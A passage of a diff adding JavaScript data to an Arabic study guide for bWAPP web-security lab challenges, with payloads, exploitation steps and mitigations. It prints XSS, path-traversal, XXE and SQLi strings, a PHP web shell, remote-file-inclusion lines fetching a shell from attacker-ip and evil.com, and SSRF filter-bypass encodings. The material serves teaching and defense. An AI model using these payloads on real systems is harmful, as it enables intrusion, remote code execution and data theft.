+          "نسخ الرابط بالكامل وفتحه في نافذة متصفح تانية أو Incognito.",
+          "التأكد من الدخول بنفس الجلسة والحساب من غير كتابة باسورد."
+        ],
+        mitigationAr: "إجبار PHP على استخدام الكوكيز فقط (`session.use_only_cookies = 1`, `session.use_trans_sid = 0`) + تفعيل `HttpOnly`, `Secure`, `SameSite`.",
+        video: "https://drive.google.com/file/d/11urI8xCy3t0MqLCS4drBKZ9_noVs2L--/view?usp=drive_link"
+      },
+      {
+        num: "10",
+        cat: "A3",
+        title: "XSS - Reflected (GET)",
+        owasp: "A3 - Cross-Site Scripting",
+        lab: "Lab 04 (XSS)",
+        param: "firstname, lastname (GET)",
+        payload: "<img src=x onerror=alert(1)>",
+        summaryAr: "السيرفر بيرد مدخلات المستخدم في صفحة HTML من غير تشفير، فالمهاجم بيبعت رابط ملغوم للضحية فيه كود JavaScript يتنفذ في متصفح الضحية بمجرد فتح الرابط.",
+        bypassAr: "مستوى Medium بيمسح وسم `<script>` الحرفي (Blacklist)، فالمهاجم بيتخطاه بوسوم وأحداث تانية زي `<img src=x onerror=alert(1)>`.",
+        stepsAr: [
+          "تجربة `<script>alert(1)<\/script>` وملاحظة إن الفلتر مسحه.",
+          "بناء Payload بديل باستخدام تاج صورة وحدث خطأ: `<img src=x onerror=alert(1)>`.",
+          "إرسال الطلب في المتصفح.",
+          "تأكيد ظهور نافذة التنبيه (alert) وتنفيذ الـ JavaScript."
+        ],
+        mitigationAr: "Context-Aware Output Encoding قبل طباعة المدخلات + تفعيل Content Security Policy (CSP) لمنع السكربتات المضمنة.",
+        video: "https://drive.google.com/file/d/1K0MZ4K8bgtuTryRE0HMzGKNxtYyNJ5KA/view?usp=drive_link"
+      },
+      {
+        num: "11",
+        cat: "A3",
+        title: "XSS - Stored (Blog)",
+        owasp: "A3 - Cross-Site Scripting",
+        lab: "Lab 04 (XSS)",
+        param: "entry (Blog submission form)",
+        payload: "<img src=x onerror=alert('XSS')>",
+        summaryAr: "النوع الأخطر من XSS: السكربت الخبيث بيتحفظ جوه قاعدة البيانات (في بوست أو تعليق)، وكل مستخدم يفتح صفحة البلوج بيتنفذ الكود في متصفحه أوتوماتيك.",
+        bypassAr: "مستوى Medium بيعتمد على فلترة غير مكتملة للوسوم أو فحص من جهة العميل (Client-side) بدل Output Encoding السليم عند القراءة من القاعدة.",
+        stepsAr: [
+          "تجربة نشر بوست نصي عادي للتأكد إنه بيتخزن ويتعرض للزوار.",
+          "كتابة الـ Payload `<img src=x onerror=alert('XSS')>` في حقل المقال.",
+          "إعادة تحميل صفحة البلوج.",
+          "تنفيذ كود الـ JavaScript تلقائياً عند كل زيارة للصفحة."
+        ],
+        mitigationAr: "Output Encoding عند عرض البيانات من قاعدة البيانات + لو محتاج Rich Text استخدم مكتبة Sanitizer موثوقة بـ Allow-list.",
+        video: "https://drive.google.com/file/d/172S0bn3ihe8YSfUIFUzO0BCkL8ca-rxy/view?usp=drive_link"
+      },
+      {
+        num: "12",
+        cat: "A4A6",
+        title: "Insecure DOR (Change Secret)",
+        owasp: "A4 - Insecure Direct Object References",
+        lab: "Lab 03 & Lab 07 (IDOR)",
+        param: "login (حقل مخفي في POST body)",
+        payload: "تغيير login=bee إلى login=admin",
+        summaryAr: "ثغرة IDOR: التطبيق بيعتمد على معرّف مبعوت من المستخدم (حقل مخفي في الفورم اسمه `login`) لتحديد مين اللي بيغيّر الـ Secret بتاعه، من غير ما يتحقق إن المستخدم له صلاحية على الحساب ده.",
+        bypassAr: "في Medium السيرفر بيثق في قيمة `login` الجاية في جسم طلب الـ POST بدل ما يجيب اسم المستخدم من الـ Session المحفوظة على السيرفر.",
+        stepsAr: [
+          "كتابة Secret جديد وتفعيل Intercept في Burp Suite والضغط على Change.",
+          "فحص جسم طلب الـ POST واكتشاف المتغير المخفي `login=bee`.",
+          "تعديل القيمة لاسم مستخدم تاني (مثلاً `admin`).",
+          "إرسال الطلب والتأكد من تغيير الـ Secret الخاص بالحساب المستهدف."
+        ],
+        mitigationAr: "تحديد هوية المستخدم دائماً من الـ Server-side Session فقط + التحقق من الملكية والصلاحية في كل طلب حساس.",
+        video: "https://drive.google.com/file/d/1Tfaf5EOcvfXw3eUs7k1Mq1DSTVI44jwa/view?usp=drive_link"
+      },
+      {
+        num: "13",
+        cat: "A4A6",
+        title: "Directory Traversal - Files",
+        owasp: "A4 - Insecure Direct Object References",
+        lab: "Lab 05 (File & Resource Attacks)",
+        param: "page (GET)",
+        payload: "....//....//....//etc/passwd (أو %2e%2e%2f)",
+        summaryAr: "الخروج بره مجلد الموقع باستخدام تسلسلات رجوع للخلف (`../`) لقراءة ملفات حساسة على السيرفر زي `/etc/passwd` أو ملفات الإعدادات.",
+        bypassAr: "مستوى Medium بيعمل `str_replace('../', '')` مرة واحدة فقط، فلو بعتنا `....//` لما يمسح `../` اللي في النص بيتبقى `../` جديدة شغالة! (أو استخدام URL Encoding).",
+        stepsAr: [
+          "ملاحظة إن `page` بيحمل ملف عادي زي `message.txt`.",
+          "تجربة `../../../../etc/passwd` وملاحظة إنه اتمنع أو اتمسح.",
+          "استخدام تخطي متداخل `....//` أو مشفر لإعادة بناء المسار.",
+          "عرض محتوى ملف `/etc/passwd` في الصفحة."
+        ],
+        mitigationAr: "استخدام Allow-list بأسماء/IDs الملفات المسموحة + فحص المسار الحقيقي بـ `realpath()` والتأكد إنه يبدأ بالمجلد المسموح.",
+        video: "https://drive.google.com/file/d/1GjdSDb5BW_mAe3e231jXKC5x3vQTnC26/view?usp=drive_link"
+      },
+      {
+        num: "14",
+        cat: "A4A6",
+        title: "Base64 Encoding (Secret)",
+        owasp: "A6 - Sensitive Data Exposure",
+        lab: "Lab 08 (Cryptographic Failures)",
+        param: "secret cookie (HTTP Cookie Header)",
+        payload: "URL-decode + Base64-decode عبر Burp Decoder",
+        summaryAr: "الاعتماد على **Base64** لإخفاء سر حساس جوه الكوكي: Base64 ده **Encoding** (تمثيل نصي) مش **Encryption** (تشفير)! أي شخص يقدر يرجعه للنص الأصلي في ثانية.",
+        bypassAr: "مستوى Medium بيلف السر بـ Base64 (مع URL encoding أحياناً)، وده لا يوفر أي سرية أو حماية تشفيرية.",
+        stepsAr: [
+          "اعتراض الطلب/الرد في Burp Suite وفحص الكوكيز.",
+          "إيجاد الكوكي المسمى `secret` وقيمته المشفرة ظاهرياً.",
+          "إرسال القيمة لـ Burp Decoder وعمل URL-decode ثم Base64-decode.",
+          "استرجاع النص الأصلي السري فوراً."
+        ],
+        mitigationAr: "عدم تخزين الأسرار عند العميل في الكوكيز أصلاً، وإذا لزم الأمر استخدام تشفير قوي مصادق عليه مثل `AES-256-GCM` بمفاتيح محفوظة على السيرفر.",
+        video: "https://drive.google.com/file/d/1VnRdwf5410Wd4u29fYiXbU4lY_4FBJxz/view?usp=drive_link"
+      },
+      {
+        num: "15",
+        cat: "A7Plus",
+        title: "Remote & Local File Inclusion (RFI/LFI)",
+        owasp: "A7 - Missing Function-Level Access Control",
+        lab: "Lab 05 (LFI & RFI)",
+        param: "language (GET)",
+        payload: "Local: /etc/passwd | Remote: http://attacker-ip/shell.txt",
+        summaryAr: "السيرفر بيعمل `include` لملف بناءً على اسم اللغة في الرابط. في **LFI** المهاجم يقرأ/ينفذ ملفات محلية على السيرفر، وفي **RFI** بيجبر السيرفر يحمل وينفذ سكربت من سيرفر خارجي بتاع المهاجم.",
+        bypassAr: "مستوى Medium بيعمل فلترة ناقصة لامتدادات الملفات أو `../` من غير ما يحصر الاختيارات في Allow-list ثابت لملفات اللغات.",
+        stepsAr: [
+          "اختيار لغة من القائمة وملاحظة معامل `language` في الرابط.",
+          "تغيير القيمة لمسار ملف محلي مثل `/etc/passwd` لاختبار LFI.",
+          "ملاحظة عرض محتوى الملف (أو تحميل ملف اختبار خارجي لـ RFI).",
+          "إثبات غياب التحقق الصارم من المسار على السيرفر."
+        ],
+        mitigationAr: "حصر القيم بـ `switch` / Allow-list صريح لملفات اللغات + تعطيل التحميل عن بعد في `php.ini` (`allow_url_include = Off`, `allow_url_fopen = Off`).",
+        video: "https://drive.google.com/file/d/1M4rvLXEoP-i1ujPHhNPsZ-qcVRvGV2LA/view?usp=drive_link"
+      },
+      {
+        num: "16",
+        cat: "A7Plus",
+        title: "XML External Entity Attacks (XXE)",
+        owasp: "A7 - Missing Function-Level Access Control",
+        lab: "Lab 05 & Lab 08 (تصنيف OWASP)",
+        param: "XML Body (POST Request)",
+        payload: "<!DOCTYPE root [<!ENTITY xxe SYSTEM 'file:///etc/passwd'>]><reset><login>&xxe;</login><secret>test</secret></reset>",
+        summaryAr: "لما محلل الـ XML (Parser) على السيرفر يقبل تعريفات الكيانات الخارجية (External Entities)، المهاجم يقدر يعرّف كيان بيشاور على ملف محلي (`file:///etc/passwd`) أو رابط داخلي (SSRF) ويطبعه في الرد.",
+        bypassAr: "محلل الـ XML في مستوى Medium مازال يسمح بتحليل الكيانات الخارجية (`LIBXML_NOENT` / External DTDs).",
+        stepsAr: [
+          "فتح التحدي والضغط على 'Any bugs?' مع اعتراض طلب الـ POST في Burp Suite.",
+          "ملاحظة جسم الـ XML اللي فيه عناصر `<login>` و `<secret>`.",
+          "إضافة `DOCTYPE` فيه `ENTITY xxe SYSTEM 'file:///etc/passwd'` واستدعاء `&xxe;` جوه `<login>`.",
+          "إرسال الطلب ورؤية محتوى `/etc/passwd` راجعاً في الاستجابة."
+        ],
+        mitigationAr: "تعطيل الـ DTDs والكيانات الخارجية تماماً في إعدادات محلل XML + تفضيل صيغة **JSON** بدلاً من XML لما ميكونش ضروري.",
+        video: "https://drive.google.com/file/d/1JudOnMpNruxXtElduK2OvuUwxrbkhL1Y/view?usp=drive_link"
+      },
+      {
+        num: "17",
+        cat: "A7Plus",
+        title: "Server Side Request Forgery (SSRF)",
+        owasp: "A7 - Missing Function-Level Access Control",
+        lab: "Lab 08 (SSRF)",
+        param: "URL / Resource target requested by server",
+        payload: "http://127.0.0.1:<port>/ (أو عنوان خدمة داخلية)",
+        summaryAr: "إجبار السيرفر نفسه إنه يبعت طلب HTTP لعناوين داخلية (زي `127.0.0.1` أو شبكة داخلية أو Cloud Metadata `169.254.169.254`) ورا الـ Firewall لعمل Port Scan أو قراءة خدمات مش متاحة من الإنترنت.",
+        bypassAr: "تحقق مستوى Medium بيفشل في منع نطاقات الـ IP الداخلية (Loopback / RFC1918) أو بيعتمد على تحليل URL ضعيف يمكن تخطيه.",
+        stepsAr: [
+          "اعتراض الطلب الخارجي اللي بيخلي السيرفر يجلب مورد معين.",
+          "تعديل الرابط المستهدف لعنوان داخلي مثل `http://127.0.0.1/` وبورت داخلي.",
+          "إرسال الطلب عبر Burp Repeater.",
+          "ملاحظة الرد أو فرق التوقيت اللي بيثبت الوصول للخدمة الداخلية."
+        ],
+        mitigationAr: "Allow-list صارم للدومينات والبورتات المسموحة + فحص الـ IP بعد حل الدومين (DNS Resolution) ومنع `127.0.0.0/8` والـ Private IPs.",
+        video: "https://drive.google.com/file/d/1T1HaPXpgtQNeWCXQskG8UrX8dFlQqDfT/view?usp=drive_link"
+      },
+      {
+        num: "18",
+        cat: "A7Plus",
+        title: "CSRF (Change Password)",
+        owasp: "A8 - Cross-Site Request Forgery",
+        lab: "Lab 07 (Session & CSRF)",
+        param: "password_curr, password_new, password_conf",
+        payload: "صفحة HTML خبيثة فيها Form بتبعت تلقائياً لـ /bWAPP/csrf_1.php",
+        summaryAr: "إجبار متصفح الضحية (وهو مسجل دخول ومعاه الكوكي شغال) إنه يبعت طلب تغيير باسورد من غير علمه بمجرد ما يفتح صفحة أو رابط من صنع المهاجم، لأن المتصفح بيبعت الكوكيز أوتوماتيك.",
+        bypassAr: "مستوى Medium لا يفرض Anti-CSRF Token عشوائي قوي مرتبط بالجلسة (أو يعتمد على فحوصات يسهل تخطيها).",
+        stepsAr: [
+          "تغيير الباسورد واعتراض الطلب في Burp Suite لفحص المعاملات.",
+          "التأكد من عدم وجود Anti-CSRF Token غير قابل للتخمين.",
+          "إنشاء صفحة HTML (PoC) تبعت فورم تغيير الباسورد تلقائياً.",
+          "فتح الصفحة أثناء تسجيل الدخول والتأكد من تغير الباسورد فعلياً."
+        ],
+        mitigationAr: "استخدام **Anti-CSRF Token** عشوائي مرتبط بالجلسة ويتفحص على السيرفر + `SameSite=Lax/Strict` على الكوكيز + طلب الباسورد الحالي.",
+        video: "https://drive.google.com/file/d/1b5Jy094Ba1TeeyVpUkpbxYVfYp3byg30/view?usp=drive_link"
+      },
+      {
+        num: "19",
+        cat: "A7Plus",
+        title: "Unrestricted File Upload",
+        owasp: "Other Bugs",
+        lab: "Lab 05 (File Upload)",
+        param: "file upload input + Content-Type Header",
+        payload: "shell.php (<?php system($_GET['cmd']); ?>) مع Content-Type: image/jpeg",
+        summaryAr: "رفع ملف تنفيذي (PHP Web Shell) في مجلد متاح عبر الويب ثم طلبه من المتصفح لتنفيذ أوامر مباشرة على السيرفر.",
+        bypassAr: "مستوى Medium بيفحص فقط `Content-Type` اللي جاي من المتصفح (وده المهاجم بيغيره بسهولة لـ `image/jpeg`) أو بيستخدم Blacklist امتدادات ضعيفة.",
+        stepsAr: [
+          "تجهيز ملف PHP Web Shell بسيط.",
+          "اعتراض طلب الرفع (Multipart POST) في Burp Proxy.",
+          "تغيير `Content-Type` إلى `image/jpeg` (أو تعديل الامتداد زي `.phtml` لو الفلتر محتاج).",
+          "طلب الملف المرفوع من المتصفح والتأكد من تنفيذ الكود على السيرفر."
+        ],
+        mitigationAr: "Allow-list للامتدادات الآمنة فقط (`.jpg`, `.png`) + فحص محتوى الملف الفعلي (Magic Bytes) + تعطيل تنفيذ السكربتات في مجلد الرفع أو تخزينه خارج الـ Web Root.",
+        video: "https://drive.google.com/file/d/102Cx6UVRQxWaFu9vXCONaR_QoitIJeIq/view?usp=drive_link"
+      }
+    ];
+
+    const LABS_DATA = [
+      {
+        num: "Lab 01",
+        title: "Introduction to Web Application Security Testing",
+        titleAr: "مقدمة في أمان تطبيقات الويب وبروتوكول HTTP",
+        linkedChallenges: "الأساس لكل التحديات (خصوصاً 01 و 03)",
+        points: [
+          "<strong>مثلث الحماية (CIA Triad):</strong> السرية <strong>Confidentiality</strong> (محدش يشوف الداتا)، السلامة <strong>Integrity</strong> (محدش يعدلها)، التوافر <strong>Availability</strong> (الخدمة شغالة).",
+          "<strong>مصطلحات أساسية:</strong> <code>Vulnerability</code> (نقطة ضعف في النظام) ← <code>Threat</code> (مصدر خطر محتمل يستغلها) ← <code>Exploit</code> (الطريقة/الكود اللي بيستغل الثغرة) ← <code>Risk</code> (احتمالية حدوث الضرر × حجم الخسارة).",
+          "<strong>الفرق بين Security Testing و Pentesting:</strong> الـ Security Testing أوسع (يشمل SAST/DAST وبدون استغلال)، أما الـ Pentesting فبيركز على محاكاة هجوم فعلي واستغلال الثغرات يدوياً لإثبات خطورتها.",
+          "<strong>معمارية Client-Server:</strong> العميل (المتصفح: HTML/CSS/JS) غير موثوق فيه ومينفعش نعتمد عليه في الحماية؛ السيرفر (Backend + DB) هو اللي لازم يتحقق من كل حاجة.",
+          "<strong>بروتوكول HTTP:</strong> بروتوكول Stateless بيشتغل فوق TCP. بيتكون الطلب من Request Line (Method + Path + Version) + Headers (`Host`, `User-Agent`, `Cookie`) + Body اختياري.",
+          "<strong>أهم HTTP Status Codes:</strong> `200 OK` (نجح) | `301/302` (تحويل Redirect) | `400` (طلب غلط) | `401` (محتاج تسجيل دخول) | `403` (ممنوع معندكش صلاحية) | `404` (مش موجود) | `500` (خطأ في السيرفر).",
+          "<strong>HTTPS:</strong> هو HTTP شغال فوق تشفير **SSL/TLS** عشان يحمي البيانات من التنصت والتعديل في الطريق."
+        ],
+        table: {
+          headers: ["HTTP Method", "الوظيفة باختصار", "ملحوظة أمان"],
+          rows: [
+            ["GET", "جلب بيانات بدون تعديل حالة السيرفر", "البيانات بتظهر في الرابط (URL) — ممنوع تحط فيها باسوردات!"],
+            ["POST", "إرسال بيانات في الـ Body لإنشاء/تعديل", "مناسب للـ Login والفورمات الحساسة"],
+            ["PUT / PATCH", "تحديث/رفع مورد كامل أو جزئي", "لو السيرفر سايبه مفتوح ممكن يترفع عليه Shell!"],
+            ["DELETE", "حذف مورد من السيرفر", "لازم يتقفل بصلاحيات صارمة"],
+            ["HEAD / OPTIONS", "جلب الـ Headers فقط / معرفة الـ Methods المسموحة", "OPTIONS بتكشف لو PUT و DELETE شغالين"]
+          ]
+        }
+      },
+      {
+        num: "Lab 02",
+        title: "Web Proxies & HTTP Method Enumeration",
+        titleAr: "البروكسي وفحص الـ HTTP Methods وأدوات الشبكة",
+        linkedChallenges: "تحضير Burp Suite + التحديات 02، 12، 19",
+        points: [
+          "<strong>HTTP Method Tampering (Verb Tampering):</strong> تغيير نوع الطلب (مثلاً من `GET` لـ `POST` أو `PUT` أو `DELETE`) لاكتشاف صلاحيات منسية أو تنفيذ أفعال غير مصرح بها.",
+          "<strong>Wireshark & TCP 3-Way Handshake:</strong> وايرشارك بيراقب حزم الشبكة (بدون تعديلها قبل الإرسال). أي اتصال TCP بيبدأ بـ 3 خطوات: `SYN` ← `SYN-ACK` ← `ACK`.",
+          "<strong>أداة `curl`:</strong> أداة سطر أوامر للتعامل المباشر مع HTTP، مثل `curl -v -X OPTIONS 192.X.Y.3` لمعرفة الـ Methods المتاحة.",
+          "<strong>أداة `dirb`:</strong> بتعمل فحص للمجلدات المخفية على السيرفر زي `/uploads` و `/admin`.",
+          "<strong>استغلال WebDAV:</strong> لو مفعّل على السيرفر، المهاجم يقدر يرفع Web Shell بأمر `PUT` (`curl --upload-file`) ويشغّل أوامر وبعدين يمسحه بـ `DELETE`!",
+          "<strong>الفرق بين Web Proxy و Proxy Server:</strong> الـ **Web Proxy** (زي Burp Suite و OWASP ZAP) بيشتغل عند العميل لاعتراض وتعديل الطلبات؛ أما الـ **Proxy Server** (زي Cloudflare) بيشتغل في النص لفلترة الترافيك وتحسين السرعة.",
+          "<strong>Burp Suite:</strong> أهم أداة في المشروع — فيها **Proxy** (اعتراض)، **Repeater** (تعديل وإعادة إرسال)، **Intruder** (هجمات آلية)، **Decoder** (فك تشفير/ترميز)، و **Comparer**."
+        ]
+      },
+      {
+        num: "Lab 03",
+        title: "Authentication Vulnerabilities & Broken Access Control",
+        titleAr: "ثغرات المصادقة والتحكم في الصلاحيات",
+        linkedChallenges: "التحديات 08 (Password Attacks)، 09 (Session ID)، 12 (IDOR)",
+        points: [
+          "<strong>أنواع المصادقة (3 عوامل):</strong> حاجة تعرفها (باسورد)، حاجة تملكها (موبايل/Token)، حاجة انت عليها (بصمة/Biometrics).",
+          "<strong>ثغرات الـ Authentication:</strong> باسوردات ضعيفة، عدم منع المحاولات المتكررة (Brute Force)، رسائل خطأ واضحة زيادة (`Invalid username` vs `Incorrect password` بتسمح بـ **Username Enumeration**)، إرسال البيانات بدون HTTPS، وتخزين الباسورد بدون Hash + Salt.",
+          "<strong>تطبيق عملي بـ Burp Intruder (Sniper):</strong> تحديد مكان الباسورد `§wrongpassword§`، تشغيل Wordlist، ثم البحث عن الـ Length المختلف أو كود `302 Found` اللي بيدل على نجاح الدخول.",
+          "<strong>Session IDs & Cookies:</strong> بما إن HTTP stateless، السيرفر بيدي المتصفح Session ID جوه Cookie عشان يعرفه في الطلبات الجاية.",
+          "<strong>أنواع التحكم في الوصول (Access Control):</strong> <strong>Vertical</strong> (مستخدم عادي يدخل على صلاحيات Admin)، <strong>Horizontal</strong> (مستخدم يشوف/يعدل بيانات مستخدم زيه)، و <strong>Context-Dependent</strong> (تخطي خطوة في عملية متعددة الخطوات).",
+          "<strong>أمثلة كسر Access Control في اللاب:</strong> تعديل كوكي `Admin=false` إلى `Admin=true`، أو إضافة `\"roleid\":2` جوه جسم JSON في طلب تعديل الإيميل."
+        ]
+      },
+      {
+        num: "Lab 04",
+        title: "Cross-Site Scripting (XSS)",
+        titleAr: "ثغرات حقن السكربتات (XSS) بأنواعها التلاتة",
+        linkedChallenges: "التحديات 10 (XSS Reflected) و 11 (XSS Stored)",
+        points: [
+          "<strong>فكرة XSS:</strong> ثغرة **Client-side** بتخلي المهاجم يحقن كود JavaScript يتنفذ جوه متصفح الضحية بسبب عدم تنظيف/ترميز المخرجات.",
+          "<strong>أهداف الهجوم:</strong> سرقة الكوكيز وجلسة المستخدم (`document.cookie`)، تسجيل ضغطات الكيبورد (Keylogging)، وحقن صفحات تصيد (Phishing).",
+          "<strong>الحماية من XSS:</strong> Output Encoding حسب السياق (HTML/JS/URL/CSS) باستخدام مكتبات موثوقة + Input Validation + تفعيل هيدر `X-Content-Type-Options` + تطبيق **Content Security Policy (CSP)**."
+        ],
+        table: {
+          headers: ["نوع XSS", "إزاي بيحصل؟", "مثال عملي"],
+          rows: [
+            ["Reflected (غير مخزن)", "المدخل في الطلب بيرجع فوراً في الرد من غير تخزين", "رابط ملغوم يبعته المهاجم للضحية فتتفتح الصفحة ويتنفذ الكود (تحدي 10)"],
+            ["Stored / Persistent (مخزن)", "الكود بيتحفظ في قاعدة البيانات ويتعرض لكل زوار الصفحة", "تعليق أو بوست في Blog بيتنفذ عند أي حد يفتح الصفحة (تحدي 11)"],
+            ["DOM-Based (Type-0)", "كود JS في الصفحة نفسه بياخد من مصدر غير آمن ويكتب في الـ DOM", "تعديل قيمة في الرابط يعالجها الـ JS مباشرة في المتصفح بدون تدخل السيرفر"]
+          ]
+        }
+      },
+      {
+        num: "Lab 05",
+        title: "File & Resource Attacks",
+        titleAr: "هجمات رفع الملفات واجتياز المسارات وتضمين الملفات",
+        linkedChallenges: "التحديات 13 (Directory Traversal)، 15 (RFI/LFI)، 19 (File Upload)",
+        points: [
+          "<strong>Arbitrary File Upload:</strong> رفع ملف خبيث (Web Shell زي PHP) على السيرفر وتشغيله للحصول على RCE. طرق تخطي الفلتر في اللاب: تغيير `Content-Type`، استخدام امتداد مش في الـ Blacklist (زي `.phtml`)، أو Null-byte/URL encoding.",
+          "<strong>حماية رفع الملفات:</strong> Allow-list للامتدادات + التحقق من الاسم من غير `../` + إعادة تسمية الملف + فحصه في مجلد مؤقت قبل نقله.",
+          "<strong>Directory/Path Traversal:</strong> استخدام `../` للصعود فوق مجلد الويب وقراءة ملفات النظام زي `/etc/passwd` أو `config.inc`. الحماية: Allow-list + عمل Canonicalize للمسار بـ `realpath()` والتأكد من بدايته.",
+          "<strong>الفرق بين Directory Traversal و LFI:</strong> الـ Traversal هدفه الأساسي قراءة/الوصول لملفات بره المجلد المسموح؛ أما **LFI (Local File Inclusion)** فهدفه تضمين وعرض **وتنفيذ** ملف محلي جوه التطبيق (عبر `include()` أو `require()`).",
+          "<strong>RFI (Remote File Inclusion):</strong> السيرفر بيضمّن وينفذ ملف جاي من رابط خارجي بتاع المهاجم (`?page=http://evil.com/shell`), وبيؤدي مباشرة لـ RCE."
+        ]
+      },
+      {
+        num: "Lab 06",
+        title: "SQL Injection Attacks",
+        titleAr: "هجمات حقن قواعد البيانات (SQLi)",
+        linkedChallenges: "التحديات 04 (GET/Search)، 05 (Boolean Blind)، 06 (Time-Based Blind)",
+        points: [
+          "<strong>فكرة SQLi:</strong> دمج مدخلات المستخدم مباشرة في جملة SQL بيسمح بكسر النص بـ `'` وتعديل منطق الاستعلام (زي `' OR '1'='1'; -- `) والتعليق بـ `#` أو `-- `.",
+          "<strong>حماية SQLi:</strong> 1) **Prepared Statements / Parameterized Queries** (فصل هيكل الكود عن البيانات). 2) Stored Procedures بشكل Parameterized. 3) Whitelist لأسماء الجداول/الأعمدة. 4) Escaping كآخر حل."
+        ],
+        table: {
+          headers: ["الفئة", "النوع الفرعي", "طريقة العمل والمثال"],
+          rows: [
+            ["In-Band (نفس القناة)", "Error-Based", "إجبار قاعدة البيانات تطلع رسالة خطأ تكشف معلومات عن الجداول والنسخة"],
+            ["In-Band (نفس القناة)", "Union-Based", "دمج نتيجة جدول تاني باستخدام `UNION SELECT 1,database(),user()...` (تحدي 04)"],
+            ["Inferential (Blind)", "Boolean-Based", "استنتاج البيانات حرف حرف من تغيّر رسالة الصفحة بين True و False مثل `substring(database(),1,1)='b'` (تحدي 05)"],
+            ["Inferential (Blind)", "Time-Based", "إجبار القاعدة على التوقف باستخدام `SLEEP()` وملاحظة تأخير الرد (تحدي 06)"],
+            ["Out-of-Band", "OOB SQLi", "إخراج البيانات عبر قناة خارجية (طلب DNS أو HTTP لسيرفر المهاجم)"]
+          ]
+        }
+      },
+      {
+        num: "Lab 07",
+        title: "Session Security & CSRF",
+        titleAr: "أمان الجلسات، IDOR، Clickjacking، وهجمات CSRF",
+        linkedChallenges: "التحديات 09 (Session ID)، 12 (IDOR)، 18 (CSRF)",
+        points: [
+          "<strong>IDOR (Insecure Direct Object References):</strong> لما التطبيق يدي صلاحية الوصول لكائن بناءً على رقم/معرّف جاي من المستخدم بدون التحقق من ملكيته — زي تعديل السعر أو الكمية `ticket_price=15` أو تغيير `login=admin`.",
+          "<strong>Clickjacking (UI Redressing):</strong> وضع صفحة الموقع الحقيقية جوه `iframe` شفاف فوق صفحة خداع عشان الضحية يدوس على زرار وهو فاكر نفسه بيدوس على حاجة تانية (هنا الضحية <em>مطلوب منه كليك</em>).",
+          "<strong>CSRF (Cross-Site Request Forgery):</strong> إجبار متصفح الضحية (وهو مسجل دخول) إنه يبعت طلب كامل يغيّر حالة في الموقع (زي تغيير الباسورد) من غير علمه لأن المتصفح بيبعت الكوكيز أوتوماتيك.",
+          "<strong>3 شروط لحدوث CSRF:</strong> (1) وجود فعل مهم يستاهل الاستغلال، (2) الاعتماد على Session Cookies فقط، (3) عدم وجود معامل عشوائي لا يمكن تخمينه (مثل الباسورد الحالي أو CSRF Token).",
+          "<strong>حماية CSRF:</strong> **Anti-CSRF Token** عشوائي عالي الإنتروبي مربوط بالجلسة (يتبعت في Hidden field أو Header ومش في الكوكيز أو URL) + `SameSite` Cookies. (ملحوظة: الاعتماد على `Referer` header ضعيف ويمكن تخطيه)."
+        ]
+      },
+      {
+        num: "Lab 08",
+        title: "Cryptographic Failures & SSRF",
+        titleAr: "أخطاء التشفير وهجمات SSRF وملف robots.txt",
+        linkedChallenges: "التحديات 14 (Base64 Secret) و 17 (SSRF)",
+        points: [
+          "<strong>SSRF (Server-Side Request Forgery):</strong> استغلال ثقة السيرفر في نفسه/شبكته الداخلية لإجباره على عمل طلبات لـ `127.0.0.1` أو شبكة داخلية أو قراءة ملفات `file:///etc/passwd` أو **Cloud Metadata** (`http://169.254.169.254/`).",
+          "<strong>طرق تخطي فلتر `127.0.0.1` في SSRF:</strong> صيغة عشرية `2130706433`، صيغة مختصرة `127.1`، صيغة Octal `017700000001`، عنوان IPv6 `::1`، تقنية **DNS Rebinding**، أو **HTTP Redirection**.",
+          "<strong>In-Band vs Blind SSRF:</strong> في In-Band رد السيرفر الداخلي بيرجع للمهاجم مباشرة؛ في Blind الرد مبيرجعش للمتصفح فنستخدم أداة خارجية زي **Burp Collaborator** لمراقبة الطلب.",
+          "<strong>حماية SSRF:</strong> تطبيق Allow-list صارم للدومينات والبورتات + منع الـ Redirects + عزل الشبكة وسياسة Firewall تمنع الاتصالات الداخلية غير الضرورية.",
+          "<strong>Cryptographic Failures (سابقاً Sensitive Data Exposure):</strong> نقل بيانات بدون تشفير (HTTP)، تخزين الباسوردات Clear-text أو بـ Hash بدون Salt، أو الاعتماد على Encoding زي **Base64** بدلاً من التشفير الفعلي.",
+          "<strong>ملف `robots.txt`:</strong> مش ثغرة في حد ذاته، لكنه بيكشف مسارات مخفية/إدارية لمحركات البحث والمهاجمين — فلازم نحمي المسارات دي بـ Access Control فعلي مش بإخفائها في `robots.txt`."
+        ]
+      }
+    ];
+
+    const DEFENSE_QA = [
+      {
+        q: "1. إيه السبب الجوهري إن مستوى Medium اتكسر في أغلب التحديات الـ 19؟",
+        a: "لأن الحماية في مستوى Medium اعتمدت غالباً على <b>Blacklisting</b> (منع رموز معينة زي <code>&lt;script&gt;</code> أو <code>;</code> أو <code>../</code>) أو فحص بدائي/عميل (Client-side) بدون فصل الكود عن البيانات وبدون <b>Allow-listing</b> أو تحقق على السيرفر."
+      },
+      {
+        q: "2. إيه الفرق بين HTML Injection و XSS؟",
+        a: "الاتنين سببهم غياب Output Encoding، بس <b>HTML Injection</b> بيحقن وسوم HTML عادية لتغيير شكل الصفحة أو عمل فورم تصيد، أما <b>XSS</b> فبيحقن كود <b>JavaScript</b> يتنفذ في متصفح الضحية (يسرق كوكيز أو ينفذ أفعال)."
+      },
+      {
+        q: "3. إيه الفرق بين OS Command Injection و PHP Code Injection؟",
+        a: "في <b>OS Command Injection</b> (تحدي 02) المهاجم بيكسر سطر أمر في الـ Shell (زي استخدام <code>|</code> مع أداة DNS)؛ أما في <b>PHP Code Injection</b> (تحدي 03) المدخل بيتنفذ جوه مفسر PHP نفسه (زي دالة <code>eval()</code>) وده بيديك قدرة تكتب كود PHP أو تشغّل أوامر نظام عبر <code>system()</code>."
+      },
+      {
+        q: "4. إزاي بنستخرج البيانات في SQL Injection لو النتيجة مش ظاهرة على الشاشة؟",
+        a: "بنستخدم <b>Blind SQL Injection</b>: لو الصفحة بتغيّر ردها بين صح وغلط نستخدم <b>Boolean-Based</b> (تحدي 05) مع <code>SUBSTRING()</code> و <code>ASCII()</code>، ولو مفيش أي تغيير في المحتوى نستخدم <b>Time-Based</b> (تحدي 06) بدالة <code>SLEEP()</code> ونقيس زمن الاستجابة."
+      },
+      {
+        q: "5. إيه الفرق بين Directory Traversal و LFI و RFI؟",
